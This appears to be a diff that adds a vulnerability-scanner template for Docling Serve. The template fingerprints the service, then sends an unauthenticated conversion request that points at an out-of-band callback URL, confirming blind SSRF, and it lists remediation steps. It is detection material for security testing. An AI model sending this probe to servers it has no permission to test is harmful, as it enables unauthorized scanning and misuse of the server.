@@ -1,0 +1,70 @@
+id: docling-serve-ssrf
+
+info:
+  name: Docling Serve - Unauthenticated URL Conversion (Blind SSRF)
+  author: pdneo
+  severity: high
+  description: |
+    Docling Serve runs without DOCLING_SERVE_API_KEY, so anyone can submit conversion jobs whose HTTP sources the server downloads. The template queues one small asynchronous job (HTML/Markdown only, OCR and table models off) for an out-of-band URL and reports when the server fetches it. Older docling-core releases also fetch private and internal addresses; current ones block non-global addresses unless DOCLINGCORE_ALLOWED_PRIVATE_IPS is set.
+  impact: |
+    Unauthenticated attackers can make the server download arbitrary URLs (internal hosts on older releases) and consume its CPU/GPU with conversion jobs.
+  remediation: |
+    Set DOCLING_SERVE_API_KEY so every conversion request needs the X-Api-Key header, keep docling-core up to date, and do not expose Docling Serve to untrusted networks.
+  reference:
+    - https://github.com/docling-project/docling-serve
+    - https://github.com/docling-project/docling-serve/blob/main/docling_serve/auth.py
+    - https://github.com/docling-project/docling-serve/blob/main/docling_serve/app.py
+  classification:
+    cpe: cpe:2.3:a:docling:docling:*:*:*:*:*:*:*:*
+  metadata:
+    max-request: 3
+    vendor: docling
+    product: docling
+  tags: docling,docling-serve,ai,ssrf,oast,misconfig,unauth,vuln
+
+flow: http(1) && http(2)
+
+http:
+  - method: GET
+    path:
+      - "{{BaseURL}}/openapi.json"
+      - "{{BaseURL}}/version"
+
+    stop-at-first-match: true
+    matchers-condition: or
+    matchers:
+      - type: regex
+        part: body
+        internal: true
+        regex:
+          - '"info":\s*\{\s*"title":\s*"Docling Serve"'
+
+      - type: regex
+        part: body
+        internal: true
+        condition: and
+        regex:
+          - '"docling-serve":\s*"[0-9]'
+          - '"docling-jobkit":\s*"'
+
+  - method: POST
+    path:
+      - "{{BaseURL}}/v1/convert/source/async"
+
+    headers:
+      Content-Type: application/json
+    body: '{"options":{"from_formats":["html","md"],"to_formats":["md"],"do_ocr":false,"do_table_structure":false},"sources":[{"kind":"http","url":"http://{{interactsh-url}}/a.html"}]}'
+
+    matchers:
+      - type: word
+        part: interactsh_protocol
+        words:
+          - "http"
+
+    extractors:
+      - type: regex
+        name: docling_core_version
+        part: interactsh_request
+        group: 1
+        regex:
+          - '(?mi)^User-Agent: docling-core/([0-9.]+)'
